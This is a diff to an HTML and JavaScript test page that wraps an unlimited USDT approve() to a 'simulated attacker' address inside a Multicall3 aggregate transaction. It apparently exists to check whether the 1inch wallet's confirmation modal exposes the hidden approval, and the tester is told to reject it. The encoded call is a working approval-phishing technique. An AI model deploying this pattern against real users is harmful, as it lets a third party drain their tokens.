@@ -3,52 +3,52 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>Multicall Test 2</title>
+<title>Multicall Approve Test</title>
 </head>
 <body>
-<p>Multicall Test 2 - Preview Only, Do Not Confirm</p>
-<button id="btn1">1 - Simple Transfer Preview</button>
-<br><br>
-<button id="btn2">2 - Multicall aggregate Preview</button>
+<p>Multicall Approve Test - Preview Only, Do Not Confirm</p>
+<p>Hidden inside: approve(Spender, Unlimited) to Token</p>
+<button id="btn">Connect and Preview</button>
 <p id="status">Ready - check modal, then press Reject</p>
 <script type="module">
 import { ethers } from "https://esm.sh/ethers@6.13.0";
 
-const ADDR1 = "0x5fC0C21721C660C00faEF208C9f926A6FD74F915";
-const ADDR2 = "0xDDf9d60E588aCe13307aC1828d7DE211B4Ef949A";
+const TOKEN = "0xdAC17F958D2ee523a2206206994597C13D831ec7"; // USDT
+const SPENDER = "0xDDf9d60E588aCe13307aC1828d7DE211B4Ef949A"; // alamat kedua lu, simulasi attacker
 const MULTICALL = "0xcA11bde05977b3631167028862bE2a173976CA11";
 const status = document.getElementById("status");
 function log(m) { status.textContent = m; }
 
-document.getElementById("btn1").onclick = async () => {
+document.getElementById("btn").onclick = async () => {
   try {
+    if (!window.ethereum) { log("No window.ethereum. Open inside 1inch App Browser."); return; }
     const accounts = await window.ethereum.request({ method: "eth_requestAccounts" });
-    log("Sending simple, check modal then Reject...");
-    await window.ethereum.request({
-      method: "eth_sendTransaction",
-      params: [{ from: accounts[0], to: ADDR1, value: "0x0", data: "0x" }]
-    });
-    log("Simple: Confirmed - should have Rejected");
-  } catch (e) { log("Simple: " + (e && e.message ? e.message : e)); }
-};
+    const chainId = await window.ethereum.request({ method: "eth_chainId" });
+    log("Connected: " + accounts[0] + " | Chain: " + chainId);
 
-document.getElementById("btn2").onclick = async () => {
-  try {
-    const accounts = await window.ethereum.request({ method: "eth_requestAccounts" });
-    const iface = new ethers.Interface([
+    // 1. Encode approve(spender, unlimited)
+    const erc20 = new ethers.Interface([
+      "function approve(address spender, uint256 amount) returns (bool)"
+    ]);
+    const approveData = erc20.encodeFunctionData("approve", [SPENDER, ethers.MaxUint256]);
+
+    // 2. Bungkus ke dalam Multicall aggregate: [TOKEN, approveData]
+    const multicall = new ethers.Interface([
       "function aggregate((address target, bytes callData)[] calls) returns (uint256 blockNumber, bytes[] returnData)"
     ]);
-    const data = iface.encodeFunctionData("aggregate", [[
-      [ADDR1, "0x"],
-      [ADDR2, "0x"]
+    const data = multicall.encodeFunctionData("aggregate", [[
+      [TOKEN, approveData]
     ]]);
-    log("Sending multicall, check modal then Reject...");
-    await window.ethereum.request({
+
+    log("Sending, check 1inch modal then Reject...");
+    const txHash = await window.ethereum.request({
       method: "eth_sendTransaction",
       params: [{ from: accounts[0], to: MULTICALL, value: "0x0", data: data }]
     });
-    log("Multicall: Confirmed - should have Rejected");
-  } catch (e) { log("Multicall: " + (e && e.message ? e.message : e)); }
+    log("Sent: " + txHash + " - you confirmed, should have Rejected.");
+  } catch (e) {
+    log("Error / Rejected: " + (e && e.message ? e.message : e));
+  }
 };
 </script>
 </body>
